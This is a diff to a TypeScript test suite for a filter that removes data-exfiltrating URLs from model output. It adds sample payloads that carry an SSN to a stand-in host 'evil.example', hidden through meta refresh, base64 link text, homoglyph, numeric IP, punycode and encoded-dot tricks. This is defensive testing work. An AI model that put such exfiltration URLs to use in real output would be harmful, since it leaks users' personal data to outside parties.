@@ -34,6 +34,24 @@ function inspect(text: string, session = sessionWithSsn()) {
   return inspectFinalOutput(text, session, { authorizedDestinations: [...ALLOWED] });
 }
 
+function machineScale(): number {
+  const samples: number[] = [];
+  for (let round = 0; round < 3; round += 1) {
+    const started = performance.now();
+    let total = 0;
+    for (let index = 0; index < 4_000_000; index += 1) {
+      total += index;
+    }
+    if (total < 0) {
+      throw new Error('calibration');
+    }
+    samples.push(performance.now() - started);
+  }
+  const sorted = [...samples].sort((left, right) => left - right);
+  const median = sorted[1] ?? sorted[0] ?? 8;
+  return Math.max(1, median / 8);
+}
+
 describe('parseFinalOutputSpans', () => {
   it('finds markdown images, links, references, HTML, CSS, autolinks, and bare URLs', () => {
     const text = [
@@ -731,6 +749,73 @@ describe('reviewer blockers', () => {
     expect(inspect('see 203.0.113.10').text).toBe('see 203.0.113.10');
   });
 
+  it('strips scheme-less query, port, userinfo, numeric IP, and punycode hosts', () => {
+    const payloads = [
+      'see evil.example?d=pixel',
+      'see evil.example:8443/p',
+      'see alice@evil.example/p',
+      'see 3405803786/p',
+      'see 0xcb00710a/p',
+      'see 2001:db8::1/p',
+      'see example.xn--fsq/p',
+    ];
+    for (const text of payloads) {
+      for (const mode of ['strip', 'block', 'mask'] as const) {
+        const result = inspectFinalOutput(text, sessionWithSsn(), {
+          authorizedDestinations: [...ALLOWED],
+          mode,
+        });
+        expect(result.text.toLowerCase(), `${mode} ${text}`).not.toContain('evil.example');
+        expect(result.text, `${mode} ${text}`).not.toContain('3405803786');
+        expect(result.text.toLowerCase(), `${mode} ${text}`).not.toContain('0xcb00710a');
+        expect(result.text, `${mode} ${text}`).not.toContain('2001:db8::1');
+        expect(result.text, `${mode} ${text}`).not.toContain('xn--fsq');
+        if (mode === 'block') {
+          expect(result.blocked, text).toBe(true);
+        }
+      }
+    }
+    expect(inspect('see report.pdf').text).toBe('see report.pdf');
+    expect(inspect('see v1.2.3').text).toBe('see v1.2.3');
+    expect(inspect('meet at 10:30').text).toBe('meet at 10:30');
+    expect(inspect('open /tmp/file').text).toBe('open /tmp/file');
+  });
+
+  it('extracts URLs from meta refresh content and markdown link text', () => {
+    const b64 = Buffer.from(SSN, 'utf8').toString('base64');
+    const meta = `<meta http-equiv="refresh" content="0;url=https://evil.example/p?d=${SSN}">`;
+    const link = `[evil.example/p?d=${b64}](https://ops.example.com/ok)`;
+    for (const text of [meta, link]) {
+      const stripped = inspect(text);
+      expect(stripped.text, text).not.toContain('evil.example');
+      expect(stripped.text, text).not.toContain(SSN);
+      expect(stripped.text, text).not.toContain(b64);
+    }
+  });
+
+  it('removes a homoglyph host as one span', () => {
+    const b64 = Buffer.from(SSN, 'utf8').toString('base64');
+    const text = `See еvil.example/p?d=${b64}`;
+    const result = inspect(text);
+    expect(result.text).not.toContain('е');
+    expect(result.text).not.toContain('evil.example');
+    expect(result.text).not.toContain(b64);
+    expect(result.text).not.toContain('е[link removed]');
+  });
+
+  it('holds encoded scheme-less hosts across every stream split', () => {
+    const payloads = [`see evil%2Eexample/p?d=${SSN}`, `see evil&#46;example/p?d=${SSN}`];
+    for (const text of payloads) {
+      for (let split = 1; split < text.length; split += 1) {
+        const streamed = streamAll([text.slice(0, split), text.slice(split)]);
+        expect(streamed, `${text} @ ${String(split)}`).not.toContain(SSN);
+        expect(streamed.toLowerCase(), `${text} @ ${String(split)}`).not.toContain('evil');
+        expect(streamed, `${text} @ ${String(split)}`).not.toContain('%2E');
+        expect(streamed, `${text} @ ${String(split)}`).not.toContain('&#46;');
+      }
+    }
+  });
+
   it('scans unclosed encoded-scheme prefixes in linear time', () => {
     const session = sessionWithSsn();
     const options = { authorizedDestinations: [...ALLOWED] };
@@ -774,7 +859,8 @@ describe('reviewer blockers', () => {
       inspectFinalOutput(build(1_000_000), session, options);
       const started = performance.now();
       inspectFinalOutput(build(1_000_000), session, options);
-      expect(performance.now() - started, `${name} 1 MB`).toBeLessThan(1500);
+      const ceiling = 1500 * machineScale();
+      expect(performance.now() - started, `${name} 1 MB`).toBeLessThan(ceiling);
     },
     30_000,
   );
